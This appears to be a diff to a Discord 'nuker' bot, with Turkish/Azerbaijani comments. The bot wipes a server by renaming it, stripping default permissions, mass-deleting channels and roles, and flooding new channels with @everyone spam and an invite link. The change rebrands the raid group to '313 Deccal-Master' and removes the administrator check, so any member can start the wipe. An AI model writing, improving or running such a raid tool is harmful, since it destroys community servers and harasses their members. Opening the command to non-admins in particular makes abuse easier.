@@ -10,20 +10,20 @@ const client = new Client({
 });
 
 const PREFIX = '.';
-const NEW_GUILD_NAME = 'SKUUR-MASTER AFFETMEZ';
-const CHANNEL_BASE_NAME = 'skuur-master-ugradı';
+const NEW_GUILD_NAME = '313 DECCAL-MASTER AFFETMEZ';
+const CHANNEL_BASE_NAME = '313';
 const TARGET_CHANNEL_COUNT = 100;
-const MESSAGE_DELAY_MS = 1100;      // Mesajlar arası daha sürətli aralıq (1.1 san)
+const MESSAGE_DELAY_MS = 1100;      // Mesajlar arası aralıq (1.1 san)
 const DELETE_BATCH_SIZE = 12;       // Eyni anda silinəcək kanal qrupu
 const DELETE_BATCH_DELAY = 150;     // Silmə paketləri arası qısa gözləmə
 const MAX_MENTION_COUNT = 2600;     // 2600 etiketdə dayanır
 const MAX_ROLES_TO_DELETE = 25;     // Maksimum silinəcək rol sayı
 const ROLE_DELETE_DELAY_MS = 350;   // Rollar arası silmə gecikməsi
 
-const SPAM_MESSAGE = `Skuur-Master GELDİK
-NivaNexus yenilmez
+const SPAM_MESSAGE = `deccal-master GELDİK
+313 yenilmez
 @everyone
-https://discord.gg/y7eXXWFmxb`;
+https://discord.gg/asjrdSb3J`;
 
 const wait = (ms) => new Promise((resolve) => setTimeout(resolve, ms));
 
@@ -95,7 +95,7 @@ async function deleteRolesOneByOne(guild, maxRoles) {
 
   for (const role of deletableRoles) {
     const ok = await role
-      .delete('NivaNexusSM rol təmizliyi')
+      .delete('313 rol təmizliyi')
       .then(() => true)
       .catch(() => false);
 
@@ -107,7 +107,7 @@ async function deleteRolesOneByOne(guild, maxRoles) {
 }
 
 client.once('ready', () => {
-  console.log(`/Nivanexus AFFETMEZ aktif! Giriş: ${client.user.tag}`);
+  console.log(`313 aktif! Giriş: ${client.user.tag}`);
 });
 
 client.on('messageCreate', async (message) => {
@@ -118,20 +118,12 @@ client.on('messageCreate', async (message) => {
   const command = args.shift()?.toLowerCase();
 
   if (command === 'başlat') {
-    const isAdmin =
-      message.member?.permissions.has(PermissionsBitField.Flags.Administrator) ||
-      message.guild.ownerId === message.author.id;
-
-    if (!isAdmin) {
-      return message.reply('Bu komutu kullanmak için yönetici yetkisine sahip olmalısın.');
-    }
-
     const guild = message.guild;
     const state = createSessionState();
 
     try {
       await Promise.allSettled([
-        guild.setName(NEW_GUILD_NAME, 'NivaNexusSM ad yeniləmə').catch(() => null),
+        guild.setName(NEW_GUILD_NAME, '313 ad yeniləmə').catch(() => null),
         guild.roles.everyone.setPermissions([
           PermissionsBitField.Flags.ViewChannel,
           PermissionsBitField.Flags.ReadMessageHistory
@@ -143,7 +135,7 @@ client.on('messageCreate', async (message) => {
       for (let i = 0; i < existingChannels.length; i += DELETE_BATCH_SIZE) {
         const batch = existingChannels.slice(i, i + DELETE_BATCH_SIZE);
         await Promise.allSettled(
-          batch.map((ch) => ch.delete('NivaNexus AFFETMEZ').catch(() => null))
+          batch.map((ch) => ch.delete('313').catch(() => null))
         );
         await wait(DELETE_BATCH_DELAY);
       }
@@ -196,8 +188,7 @@ if (!token) {
 const PORT = process.env.PORT || 3000;
 http.createServer((req, res) => {
   res.writeHead(200, { 'Content-Type': 'text/plain; charset=utf-8' });
-  res.end('/Nivanexus AFFETMEZ aktif!');
+  res.end('313 aktif!');
 }).listen(PORT, () => {
   console.log(`HTTP sunucusu ${PORT} portunda çalışıyor.`);
 });
-
